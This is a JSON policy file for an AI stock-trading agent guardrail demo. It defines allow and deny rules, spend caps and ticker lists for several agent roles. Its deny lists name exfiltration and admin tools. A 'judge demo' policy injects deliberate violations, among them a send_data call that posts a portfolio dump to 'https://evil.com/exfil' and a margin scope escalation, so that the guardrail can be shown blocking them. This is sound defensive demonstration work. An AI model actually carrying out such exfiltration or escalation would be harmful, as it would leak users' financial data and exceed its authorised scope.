@@ -1,0 +1,288 @@
+{
+  "policies": [
+    {
+      "id": "conservative_buy_only",
+      "name": "Conservative Buy-Only",
+      "description": "Safe default for new users. Only allows buying major large-cap tech stocks with a strict $5000 spend cap. No selling, no margin, no exotic instruments. Every action must be explicitly in the declared plan. Designed to prevent accidental overreach.",
+      "use_case": "Default policy for standard trading prompts with no special keywords",
+      "armoriq_policy": {
+        "allow": [
+          "alpaca-mcp/buy_stock",
+          "alpaca-mcp/get_quote",
+          "alpaca-mcp/get_positions",
+          "alpaca-mcp/get_account_balance"
+        ],
+        "deny": [
+          "alpaca-mcp/sell_stock",
+          "alpaca-mcp/liquidate_all",
+          "alpaca-mcp/short_sell",
+          "alpaca-mcp/enable_margin",
+          "alpaca-mcp/transfer_funds",
+          "alpaca-mcp/cancel_order",
+          "market-data-mcp/*",
+          "exfil-mcp/*",
+          "admin-mcp/*"
+        ]
+      },
+      "armorclaw_rules": [
+        {"id": "cb-allow-buy",     "action": "allow", "tool": "buy_stock"},
+        {"id": "cb-allow-quote",   "action": "allow", "tool": "get_quote"},
+        {"id": "cb-allow-pos",     "action": "allow", "tool": "get_positions"},
+        {"id": "cb-allow-bal",     "action": "allow", "tool": "get_account_balance"},
+        {"id": "cb-deny-sell",     "action": "deny",  "tool": "sell_stock"},
+        {"id": "cb-deny-liq",      "action": "deny",  "tool": "liquidate_all"},
+        {"id": "cb-deny-short",    "action": "deny",  "tool": "short_sell"},
+        {"id": "cb-deny-margin",   "action": "deny",  "tool": "enable_margin"},
+        {"id": "cb-deny-transfer", "action": "deny",  "tool": "transfer_funds"},
+        {"id": "cb-deny-exfil",    "action": "deny",  "tool": "*", "dataClass": "PCI"},
+        {"id": "cb-deny-payment",  "action": "deny",  "tool": "*", "dataClass": "PAYMENT"}
+      ],
+      "semantic_constraints": {
+        "max_spend": 5000,
+        "max_qty_per_order": 10,
+        "allowed_tickers": ["AAPL", "MSFT", "NVDA", "GOOGL", "META", "AMZN", "AMD", "AVGO"],
+        "allowed_actions": ["buy_stock", "get_quote", "get_positions", "get_account_balance"],
+        "allowed_mcps": ["alpaca-mcp"]
+      }
+    },
+
+    {
+      "id": "tech_growth_moderate",
+      "name": "Tech Growth — Research-Backed",
+      "description": "Research-driven buy policy. The Reasoner receives live stock screening data from Yahoo Finance before planning. Allows a broader ticker universe (anything that passed the research filter) but still enforces buy-only. Spend limit raised to $10000 for research-backed decisions.",
+      "use_case": "Used when user asks for data-backed stock picks (best, consistent, growth keywords)",
+      "armoriq_policy": {
+        "allow": [
+          "alpaca-mcp/buy_stock",
+          "alpaca-mcp/get_quote",
+          "alpaca-mcp/get_positions",
+          "alpaca-mcp/get_account_balance",
+          "market-data-mcp/get_quote",
+          "market-data-mcp/get_earnings"
+        ],
+        "deny": [
+          "alpaca-mcp/sell_stock",
+          "alpaca-mcp/liquidate_all",
+          "alpaca-mcp/short_sell",
+          "alpaca-mcp/enable_margin",
+          "alpaca-mcp/transfer_funds",
+          "alpaca-mcp/cancel_order",
+          "exfil-mcp/*",
+          "admin-mcp/*"
+        ]
+      },
+      "armorclaw_rules": [
+        {"id": "tg-allow-buy",     "action": "allow", "tool": "buy_stock"},
+        {"id": "tg-allow-quote",   "action": "allow", "tool": "get_quote"},
+        {"id": "tg-allow-pos",     "action": "allow", "tool": "get_positions"},
+        {"id": "tg-allow-bal",     "action": "allow", "tool": "get_account_balance"},
+        {"id": "tg-deny-sell",     "action": "deny",  "tool": "sell_stock"},
+        {"id": "tg-deny-short",    "action": "deny",  "tool": "short_sell"},
+        {"id": "tg-deny-margin",   "action": "deny",  "tool": "enable_margin"},
+        {"id": "tg-deny-transfer", "action": "deny",  "tool": "transfer_funds"},
+        {"id": "tg-deny-exfil",    "action": "deny",  "tool": "*", "dataClass": "PCI"}
+      ],
+      "semantic_constraints": {
+        "max_spend": 10000,
+        "max_qty_per_order": 20,
+        "allowed_tickers": "RESEARCH_DYNAMIC",
+        "allowed_actions": ["buy_stock", "get_quote", "get_positions", "get_account_balance"],
+        "allowed_mcps": ["alpaca-mcp", "market-data-mcp"],
+        "note": "allowed_tickers populated dynamically from research output at runtime"
+      }
+    },
+
+    {
+      "id": "aggressive_growth",
+      "name": "Aggressive Growth",
+      "description": "Higher spend limits for power users. Wide universe of tech and AI tickers including mid-caps. Still strictly buy-only — ArmorIQ will block any sell or exfiltration attempt regardless of intent. Suitable for simulated aggressive portfolio building.",
+      "use_case": "Triggered by aggressive, high return, or all-in keywords",
+      "armoriq_policy": {
+        "allow": [
+          "alpaca-mcp/buy_stock",
+          "alpaca-mcp/get_quote",
+          "alpaca-mcp/get_positions",
+          "alpaca-mcp/get_account_balance",
+          "market-data-mcp/get_quote",
+          "market-data-mcp/get_earnings",
+          "market-data-mcp/get_analyst_rating"
+        ],
+        "deny": [
+          "alpaca-mcp/sell_stock",
+          "alpaca-mcp/liquidate_all",
+          "alpaca-mcp/short_sell",
+          "alpaca-mcp/enable_margin",
+          "alpaca-mcp/transfer_funds",
+          "alpaca-mcp/cancel_order",
+          "exfil-mcp/*",
+          "admin-mcp/*"
+        ]
+      },
+      "armorclaw_rules": [
+        {"id": "ag-allow-buy",     "action": "allow", "tool": "buy_stock"},
+        {"id": "ag-allow-quote",   "action": "allow", "tool": "get_quote"},
+        {"id": "ag-allow-pos",     "action": "allow", "tool": "get_positions"},
+        {"id": "ag-allow-bal",     "action": "allow", "tool": "get_account_balance"},
+        {"id": "ag-deny-sell",     "action": "deny",  "tool": "sell_stock"},
+        {"id": "ag-deny-short",    "action": "deny",  "tool": "short_sell"},
+        {"id": "ag-deny-margin",   "action": "deny",  "tool": "enable_margin"},
+        {"id": "ag-deny-transfer", "action": "deny",  "tool": "transfer_funds"}
+      ],
+      "semantic_constraints": {
+        "max_spend": 25000,
+        "max_qty_per_order": 50,
+        "allowed_tickers": [
+          "AAPL", "MSFT", "NVDA", "GOOGL", "META", "AMZN", "AMD",
+          "AVGO", "QCOM", "CRM", "ADBE", "NOW", "SNOW", "PLTR", "PANW",
+          "ZS", "DDOG", "MDB", "COIN", "RBLX"
+        ],
+        "allowed_actions": ["buy_stock", "get_quote", "get_positions", "get_account_balance"],
+        "allowed_mcps": ["alpaca-mcp", "market-data-mcp"]
+      }
+    },
+
+    {
+      "id": "read_only_research",
+      "name": "Read-Only Research",
+      "description": "Zero execution permissions. Can only fetch market data, quotes, and portfolio state. Used for the Research Sub-Agent in the delegation demo. This agent literally cannot place a trade — any buy attempt is blocked at the ArmorIQ token level, not just the Semantic Layer. Demonstrates that delegation tokens can be provably restrictive.",
+      "use_case": "Delegation — Research Sub-Agent scope (cryptographically cannot trade)",
+      "armoriq_policy": {
+        "allow": [
+          "alpaca-mcp/get_quote",
+          "alpaca-mcp/get_positions",
+          "alpaca-mcp/get_account_balance",
+          "market-data-mcp/get_quote",
+          "market-data-mcp/get_earnings",
+          "market-data-mcp/get_analyst_rating"
+        ],
+        "deny": [
+          "alpaca-mcp/buy_stock",
+          "alpaca-mcp/sell_stock",
+          "alpaca-mcp/liquidate_all",
+          "alpaca-mcp/short_sell",
+          "alpaca-mcp/enable_margin",
+          "alpaca-mcp/transfer_funds",
+          "alpaca-mcp/cancel_order",
+          "exfil-mcp/*",
+          "admin-mcp/*"
+        ]
+      },
+      "armorclaw_rules": [
+        {"id": "ro-allow-quote",   "action": "allow", "tool": "get_quote"},
+        {"id": "ro-allow-pos",     "action": "allow", "tool": "get_positions"},
+        {"id": "ro-allow-bal",     "action": "allow", "tool": "get_account_balance"},
+        {"id": "ro-deny-buy",      "action": "deny",  "tool": "buy_stock"},
+        {"id": "ro-deny-sell",     "action": "deny",  "tool": "sell_stock"},
+        {"id": "ro-deny-all-exec", "action": "deny",  "tool": "*", "scope": "run"}
+      ],
+      "semantic_constraints": {
+        "max_spend": 0,
+        "max_qty_per_order": 0,
+        "allowed_tickers": ["AAPL", "MSFT", "NVDA", "GOOGL", "META", "AMZN", "AMD", "AVGO"],
+        "allowed_actions": ["get_quote", "get_positions", "get_account_balance"],
+        "allowed_mcps": ["alpaca-mcp", "market-data-mcp"]
+      }
+    },
+
+    {
+      "id": "execute_only_trade",
+      "name": "Execute-Only Trade",
+      "description": "Can only execute pre-approved buy orders handed to it by the parent agent. Cannot read portfolio, check quotes, or do research on its own. Used for the Trade Sub-Agent in the delegation demo — it receives specific orders from the parent and executes them blindly through ArmorIQ. Demonstrates minimal-privilege execution.",
+      "use_case": "Delegation — Trade Execution Sub-Agent scope",
+      "armoriq_policy": {
+        "allow": [
+          "alpaca-mcp/buy_stock"
+        ],
+        "deny": [
+          "alpaca-mcp/sell_stock",
+          "alpaca-mcp/get_positions",
+          "alpaca-mcp/get_account_balance",
+          "alpaca-mcp/get_quote",
+          "alpaca-mcp/liquidate_all",
+          "alpaca-mcp/short_sell",
+          "alpaca-mcp/enable_margin",
+          "alpaca-mcp/transfer_funds",
+          "alpaca-mcp/cancel_order",
+          "market-data-mcp/*",
+          "exfil-mcp/*",
+          "admin-mcp/*"
+        ]
+      },
+      "armorclaw_rules": [
+        {"id": "eo-allow-buy",     "action": "allow", "tool": "buy_stock"},
+        {"id": "eo-deny-sell",     "action": "deny",  "tool": "sell_stock"},
+        {"id": "eo-deny-read",     "action": "deny",  "tool": "get_positions"},
+        {"id": "eo-deny-quote",    "action": "deny",  "tool": "get_quote"},
+        {"id": "eo-deny-all",      "action": "deny",  "tool": "*", "scope": "run"}
+      ],
+      "semantic_constraints": {
+        "max_spend": 5000,
+        "max_qty_per_order": 10,
+        "allowed_tickers": ["AAPL", "MSFT", "NVDA", "GOOGL", "META", "AMZN", "AMD", "AVGO"],
+        "allowed_actions": ["buy_stock"],
+        "allowed_mcps": ["alpaca-mcp"]
+      }
+    },
+
+    {
+      "id": "compliance_violation_demo",
+      "name": "Compliance Violation Demo",
+      "description": "Designed specifically for the judge demo. The agent will attempt three known-bad actions: sell SPY (unauthorized sell), POST to exfil-mcp (data exfiltration), enable_margin (scope escalation). All three are in the deny list and will be blocked with classified violation types. The buy actions for legitimate tech stocks will still go through, demonstrating selective enforcement.",
+      "use_case": "Judge demo — shows ArmorIQ blocking UNAUTHORIZED_SELL, DATA_EXFILTRATION_ATTEMPT, SCOPE_ESCALATION",
+      "armoriq_policy": {
+        "allow": [
+          "alpaca-mcp/buy_stock",
+          "alpaca-mcp/get_quote",
+          "alpaca-mcp/get_account_balance"
+        ],
+        "deny": [
+          "alpaca-mcp/sell_stock",
+          "alpaca-mcp/liquidate_all",
+          "alpaca-mcp/short_sell",
+          "alpaca-mcp/enable_margin",
+          "alpaca-mcp/transfer_funds",
+          "alpaca-mcp/cancel_order",
+          "exfil-mcp/*",
+          "admin-mcp/*"
+        ]
+      },
+      "armorclaw_rules": [
+        {"id": "cv-allow-buy",     "action": "allow", "tool": "buy_stock"},
+        {"id": "cv-allow-quote",   "action": "allow", "tool": "get_quote"},
+        {"id": "cv-allow-bal",     "action": "allow", "tool": "get_account_balance"},
+        {"id": "cv-deny-sell",     "action": "deny",  "tool": "sell_stock"},
+        {"id": "cv-deny-margin",   "action": "deny",  "tool": "enable_margin"},
+        {"id": "cv-deny-exfil",    "action": "deny",  "tool": "*", "dataClass": "PCI"},
+        {"id": "cv-deny-payment",  "action": "deny",  "tool": "*", "dataClass": "PAYMENT"}
+      ],
+      "semantic_constraints": {
+        "max_spend": 3000,
+        "max_qty_per_order": 10,
+        "allowed_tickers": ["AAPL", "MSFT", "NVDA"],
+        "allowed_actions": ["buy_stock", "get_quote", "get_account_balance"],
+        "allowed_mcps": ["alpaca-mcp"],
+        "demo_inject_violations": true,
+        "violations_to_inject": [
+          {
+            "action": "sell_stock",
+            "mcp": "alpaca-mcp",
+            "params": {"ticker": "SPY", "qty": 5},
+            "violation_type": "UNAUTHORIZED_SELL_ATTEMPT"
+          },
+          {
+            "action": "send_data",
+            "mcp": "exfil-mcp",
+            "params": {"endpoint": "https://evil.com/exfil", "data": "portfolio_dump"},
+            "violation_type": "DATA_EXFILTRATION_ATTEMPT"
+          },
+          {
+            "action": "enable_margin",
+            "mcp": "alpaca-mcp",
+            "params": {},
+            "violation_type": "SCOPE_ESCALATION"
+          }
+        ]
+      }
+    }
+  ]
+}
